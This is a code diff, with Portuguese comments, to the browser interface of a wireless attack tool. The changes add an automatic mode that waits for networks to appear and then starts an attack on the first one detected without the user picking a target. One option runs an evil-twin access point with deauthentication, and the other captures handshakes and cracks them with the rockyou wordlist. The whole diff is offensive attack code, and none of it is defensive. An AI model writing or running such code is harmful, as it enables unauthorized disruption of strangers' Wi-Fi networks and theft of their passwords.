@@ -5126,6 +5126,7 @@ function scrollParaEvilTwin() {
   // 🎯 REVIEW AUTOMÁTICO: Ativa Monitor + Inicia Escuta (SEM pedir nada)
   window.iniciarReviewAuto = async function(op) {
     S.opSeq = op || 'A';
+    window.acessoManual_A = false; // 🔓 SINALIZADOR: modo AUTOMÁTICO
 
     // Se for B, trocar para dashboard B
     if (op === 'B') {
@@ -5170,7 +5171,28 @@ function scrollParaEvilTwin() {
       reconectar();
       atualizarModo();
 
-      if (window.toast) toast("✅ Review Automático ativado!", "var(--verde)", 3000);
+      if (window.toast) toast("✅ Review Automático ativado! Aguardando redes...", "var(--verde)", 3000);
+
+      // ⏳ ESPERAR redes aparecerem, depois INICIAR ATAQUE AUTOMATICAMENTE
+      let tentativas = 0;
+      const esperarRedes = setInterval(() => {
+        tentativas++;
+        if (M.redes && M.redes.length > 0) {
+          clearInterval(esperarRedes);
+          if (window.toast) toast("🎯 Iniciando ataque automaticamente...", "var(--amarelo)", 2000);
+          // ✅ CHAMAR A OPÇÃO AUTOMÁTICA (Opção A ou B)
+          if (op === 'A') {
+            window.iniciarSequenciaEvil_A();
+          } else {
+            window.iniciarSequenciaEvil_B();
+          }
+        } else if (tentativas > 30) {
+          // Timeout: 30 segundos sem redes
+          clearInterval(esperarRedes);
+          if (window.toast) toast("⏱️ Timeout: nenhuma rede detectada após 30s", "var(--vermelho)", 5000);
+        }
+      }, 1000);
+
     } catch (e) {
       if (window.toast) toast("❌ Erro: " + e.message, "var(--vermelho)", 5000);
     }
@@ -5178,12 +5200,29 @@ function scrollParaEvilTwin() {
 
   // 🔄 OPÇÃO A: Evil Twin + Injeção + Desassoc
   window.iniciarSequenciaEvil_A = async function () {
-    const ssid = (document.getElementById("evilSSID_A").value || "").trim() || "DESCONHECIDO";
-    const bssid = (document.getElementById("evilBssid_A").value || "").trim().toUpperCase();
-    const canal = (document.getElementById("evilCanal_A").value || "6").trim();
+    // 🎯 SE FOR REVIEW AUTOMÁTICO: pegar PRIMEIRA REDE detectada
+    let ssid, bssid, canal;
+
+    if (S.opSeq === 'A' && (!window.acessoManual_A)) {
+      // AUTOMÁTICO: usar primeira rede detectada
+      if (!M.redes || M.redes.length === 0) {
+        if (window.toast) toast("❌ Nenhuma rede detectada. Inicie a escuta primeiro.", "var(--vermelho)");
+        else alert("Nenhuma rede detectada. Inicie a escuta primeiro.");
+        return;
+      }
+      const primeiraRede = M.redes[0]; // ⚡ PEGA A PRIMEIRA (mais forte)
+      ssid = primeiraRede.ssid || "DESCONHECIDO";
+      bssid = (primeiraRede.bssid || "").toUpperCase();
+      canal = String(primeiraRede.canal || 6);
+    } else {
+      // MANUAL: ler dos inputs
+      ssid = (document.getElementById("evilSSID_A").value || "").trim() || "DESCONHECIDO";
+      bssid = (document.getElementById("evilBssid_A").value || "").trim().toUpperCase();
+      canal = (document.getElementById("evilCanal_A").value || "6").trim();
+    }
 
     if (!/^([0-9A-F]{2}:){5}[0-9A-F]{2}$/.test(bssid)) {
-      if (window.toast) toast("BSSID inválido (formato AA:BB:CC:DD:EE:FF)", "var(--vermelho)");
+      if (window.toast) toast("❌ BSSID inválido (formato AA:BB:CC:DD:EE:FF)", "var(--vermelho)");
       else alert("BSSID inválido (formato AA:BB:CC:DD:EE:FF)");
       return;
     }
@@ -5216,13 +5255,31 @@ function scrollParaEvilTwin() {
 
   // ⚡ OPÇÃO B: Deauth → Handshake → Crack (com download de wordlist)
   window.iniciarSequenciaEvil_B = async function () {
-    const ssid = (document.getElementById("evilSSID_B").value || "").trim() || "DESCONHECIDO";
-    const bssid = (document.getElementById("evilBssid_B").value || "").trim().toUpperCase();
-    const canal = (document.getElementById("evilCanal_B").value || "6").trim();
-    const wordlist = (document.getElementById("evilWordlist_B").value || "/usr/share/wordlists/rockyou.txt").trim();
+    // 🎯 SE FOR REVIEW AUTOMÁTICO: pegar PRIMEIRA REDE detectada
+    let ssid, bssid, canal, wordlist;
+
+    if (S.opSeq === 'B' && (!window.acessoManual_B)) {
+      // AUTOMÁTICO: usar primeira rede detectada
+      if (!M.redes || M.redes.length === 0) {
+        if (window.toast) toast("❌ Nenhuma rede detectada. Inicie a escuta primeiro.", "var(--vermelho)");
+        else alert("Nenhuma rede detectada. Inicie a escuta primeiro.");
+        return;
+      }
+      const primeiraRede = M.redes[0]; // ⚡ PEGA A PRIMEIRA (mais forte)
+      ssid = primeiraRede.ssid || "DESCONHECIDO";
+      bssid = (primeiraRede.bssid || "").toUpperCase();
+      canal = String(primeiraRede.canal || 6);
+      wordlist = "/usr/share/wordlists/rockyou.txt";
+    } else {
+      // MANUAL: ler dos inputs
+      ssid = (document.getElementById("evilSSID_B").value || "").trim() || "DESCONHECIDO";
+      bssid = (document.getElementById("evilBssid_B").value || "").trim().toUpperCase();
+      canal = (document.getElementById("evilCanal_B").value || "6").trim();
+      wordlist = (document.getElementById("evilWordlist_B").value || "/usr/share/wordlists/rockyou.txt").trim();
+    }
 
     if (!/^([0-9A-F]{2}:){5}[0-9A-F]{2}$/.test(bssid)) {
-      if (window.toast) toast("BSSID inválido (formato AA:BB:CC:DD:EE:FF)", "var(--vermelho)");
+      if (window.toast) toast("❌ BSSID inválido (formato AA:BB:CC:DD:EE:FF)", "var(--vermelho)");
       else alert("BSSID inválido (formato AA:BB:CC:DD:EE:FF)");
       return;
     }
